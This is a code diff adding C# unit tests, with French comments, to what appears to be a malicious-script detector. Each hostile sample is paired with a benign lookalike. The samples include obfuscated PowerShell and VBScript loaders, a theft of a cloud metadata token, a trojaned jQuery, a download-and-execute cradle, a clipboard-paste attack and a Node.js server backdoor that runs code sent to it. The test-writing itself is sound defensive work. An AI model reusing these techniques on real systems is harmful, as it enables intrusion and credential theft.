@@ -191,6 +191,43 @@ internal static class ScriptBrainTests
 
         WebTests(truth, url);
 
+        // 14. Défauts vus au labo le 18/12 au soir : contenu encodé en morceaux, textes chiffrés octet par octet, PowerShell caché
+        // par un mot parasite dans un VBScript, jeton d'un serveur en nuage, bibliothèque web piégée.
+        string filler = "Write-Output 'essai'\n" + string.Concat(Enumerable.Range(1, 120).Select(k => $"# ligne sans effet numero {k} {k * 7919:X}\n"));
+        string whole = Convert.ToBase64String(Text(filler));
+        var pieces = Enumerable.Range(0, 25).Select(k => whole.Substring(k * (whole.Length / 25), k == 24 ? whole.Length - 24 * (whole.Length / 25) : whole.Length / 25)).ToList();
+        string list = "$p = @(\r\n" + string.Join(",\r\n", pieces.Select(p => "'" + p + "'")) + "\r\n)\r\n";
+        Caught("programme encodé coupé en vingt-cinq morceaux", list + S("$b = [Convert]::From", "Base64String(($p -join ''))\r\n& ([Script", "Block]::Create([Text.Encoding]::UTF8.GetString($b)))\r\n"), "outil.ps1");
+        Calm("liste d'images encodées", list + S("$n = 0; foreach ($i in $p) { [IO.File]::WriteAllBytes(\"icone$n.png\", [Convert]::From", "Base64String($i)); $n++ }\r\n"), "icones.ps1");
+
+        string Bytes(string t) => "@(" + string.Join(",", t.Select((c, k) => k % 2 == 0 ? $"0x{c ^ 222:X2}" : $"({(c ^ 222) / 2}+{(c ^ 222) - (c ^ 222) / 2})")) + ")";
+        string[] secret = [S("System.Net.Web", "Client"), S("System.Reflec", "tion.Assembly"), url + "a", "UTF8", "bonjour", "GetString"];
+        Caught("textes chiffrés octet par octet", "function Zeta { param($b) $s=''; for($i=0;$i -lt $b.Length;$i++){ $s += [char]($b[$i] -bxor 222) }; return $s }\r\n" +
+            string.Concat(secret.Select((t, k) => $"$v{k} = Zeta ({Bytes(t)})\r\n")), "compte.ps1");
+        Calm("somme de contrôle d'une liste d'octets", "function Get-Somme([byte[]]$b) { $s = 0; foreach ($o in $b) { $s = $s -bxor $o }; return $s }\r\nGet-Somme @(0x01,0x02,0x03,0x10)\r\nGet-Somme @(12,13,14)\r\n", "somme.ps1");
+
+        string masked = ("function Duis($Con){$Orn=4;do{$Eff+=$Con[$Orn];$Orn+=5}until(!$Con[$Orn]);return $Eff}; function Autre($a){ return $a }; $x=Duis 'abcdoefghoijkl'; Write-Output $x; " +
+                         string.Join("; ", Enumerable.Range(1, 12).Select(k => $"$bonjour{k} = {k}"))).Replace("o", "Caps", StringComparison.Ordinal);
+        Caught("PowerShell caché dans un VBScript par un mot parasite", "Afk = \"\"\r\n" + string.Concat(masked.Chunk(30).Select(p => "'bruit\r\nAfk = Afk + \"" + new string(p) + "\"\r\n")) +
+            S("Afk = Replace(Afk, \"Caps\", \"o\")\r\nSet Oq = CreateObject(\"Shell.Appli\" & \"cation\")\r\nOq.ShellExec", "ute \"power", "shell.exe\", Chr(34) & Afk & Chr(34), \"\", \"\", 0\r\n"), "Commande.vbs");
+        Calm("VBScript qui écrit un rapport", "Html = \"<html>\"\r\n" + string.Concat(Enumerable.Range(1, 20).Select(k => $"Html = Html & \"<p>Ligne {k} : @NOM@ a fini</p>\"\r\n")) +
+            "Html = Replace(Html, \"@NOM@\", \"Jean\")\r\nSet f = CreateObject(\"Scripting.FileSystemObject\").CreateTextFile(\"rapport.html\", True)\r\nf.Write Html\r\nf.Close\r\n", "rapport.vbs");
+
+        string cloud = S("http://169.254.", "169.254/metadata/");
+        Caught("jeton d'un serveur en nuage déposé dans un dossier web", "$r = Invoke-WebRequest -Uri '" + cloud + "identity/oauth2/token?api-version=2018-02-01' -Headers @{Metadata='true'}\r\n$r.Content | Out-File C:\\inetpub\\wwwroot\\t.txt\r\n", "t.ps1");
+        Calm("jeton d'un serveur en nuage utilisé sur place", "$j = Invoke-RestMethod -Headers @{Metadata='true'} -Uri '" + cloud + "identity/oauth2/token?api-version=2018-02-01'\r\n" +
+            "Invoke-RestMethod -Headers @{ Authorization = \"Bearer $($j.access_token)\" } -Uri 'https://management.azure.com/subscriptions'\r\n", "azure.ps1");
+
+        string library = "/*! jQuery v3.7.1 | (c) OpenJS Foundation */\n!function(e,t){\"use strict\";" + string.Concat(Enumerable.Repeat("var a=[],r=Object.getPrototypeOf;function i(e){return e}", 120)) + "}(window);\n";
+        Caught("jQuery piégé pour les téléphones", "if (window.matchMedia(\"(pointer:coarse)\").matches) { location.replace(\"https://essai.invalid/jeu\"); }\n" + library, "jquery.min.js");
+        Calm("jQuery d'origine", library + "document.getElementById(\"aller\").onclick = function () { location.href = \"https://essai.invalid/compte\"; };\n", "jquery.min.js");
+
+        // Installation officielle d'un outil connu : notée, plus comptée comme un virus. À une autre adresse : toujours arrêtée.
+        string Tools(string address) => "@echo off\r\n" + S("power", "shell.exe -NoProfile -ExecutionPolicy Bypass -Command i", "ex ((New-Object System.Net.Web", "Client).Download", "String('") + address + "')); choco upgrade -y python\r\n";
+        var official = Scan(Tools("https://community.chocolatey.org/install.ps1"), "install_tools.bat");
+        var elsewhere = Scan(Tools("https://community.chocolatey.org.essai.invalid/install.ps1"), "install_tools.bat");
+        truth($"Installation officielle d'un outil connu ({official.Score}, ailleurs {elsewhere.Score})", official.Verdict == Verdict.Clean && elsewhere.Score >= 75, "permise à l'adresse de l'éditeur seulement");
+
         // 13. Défauts vus au labo le 18/12 : gros VBScript qui bâtit sa commande, batch aux noms en émojis, image qui devient
         // programme, adresses dans un texte encodé, code noyé sous des calculs inutiles.
         string parentheses = "Function Duis ([String]$Con){$Eff='';For($Orn=4;$Orn -lt $Con.Length-1;$Orn+=(4+1)){$Eff+=$Con.'Substring'($Orn,1)}$Eff}";
@@ -316,6 +353,13 @@ internal static class ScriptBrainTests
             S("const p = path.join(os.tmpdir(), 'upd.exe'); const r = await fetch('", url, "u.bin'); fs.writeFileSync(p, Buffer.from(await r.arrayBuffer())); spa", "wn(p, [], { detached: true }).unref();\n"), "maj.mjs", "Downloader", 70);
         Bad("page web qui place une commande dans le presse-papiers", "document.addEventListener('DOMContentLoaded', function () { var b = document.getElementById('v'); b.addEventListener('click', function () {\n" +
             S(" var t = document.createElement('textarea'); t.value = 'power", "shell -w h -c \"iw", "r ", url, "x | ie", "x\"'; document.body.appendChild(t); t.select(); document.execCommand('copy'); }); });\n"), "verif.js", "PastedCommand", 85);
+
+        // Serveur web détourné : une demande imaginaire lui est présentée dans le bac à sable.
+        string hook = S("(nom, q, r) { if (q && q.method === 'POST') { let b = ''; q.on('data', x => b += x); q.on('end', () => { r.end(String(new Func", "tion(b)())); }); return true; } return avant.apply(this, arguments); };\n");
+        Bad("serveur web détourné pour exécuter ce qu'on lui envoie", "const http = require('http'); const avant = http.Server.prototype.emit;\nhttp.Server.prototype.emit = function " + hook, "index.js", "ServerBackdoor", 85);
+        Bad("le même, aux noms cachés", "const h = process.mainModule.require('ht' + 'tp'); const P = h.Server['proto' + 'type']; const c = ['em', 'it'].join(''); const avant = P[c];\nP[c] = function " + hook, "index.js", "RemoteCode", 85);
+        Fine("mesure du temps de réponse d'un serveur", "const http = require('http'); const avant = http.Server.prototype.emit;\nhttp.Server.prototype.emit = function (nom, q, r) { if (nom === 'request') { const t = Date.now(); r.on('finish', () => console.log(q.method, Date.now() - t)); if (q.method === 'POST') { console.log('envoi'); } } return avant.apply(this, arguments); };\n", "mesure.js");
+        Fine("serveur Node qui lit du JSON", "require('http').createServer((q, r) => { let b = ''; q.on('data', x => b += x); q.on('end', () => { try { r.end(JSON.stringify({ n: Object.keys(JSON.parse(b)).length })); } catch (e) { r.end('invalide'); } }); }).listen(3000);\n", "api.js");
 
         // Code rangé dans une chaîne de blocs : les adresses des nœuds sont brouillées dans le script.
         string Veiled(string t) => "[" + string.Join(",", t.Select(c => (c ^ 23).ToString(System.Globalization.CultureInfo.InvariantCulture))) + "].map(function(c){return String.fromCharCode(c^23)}).join(\"\")";
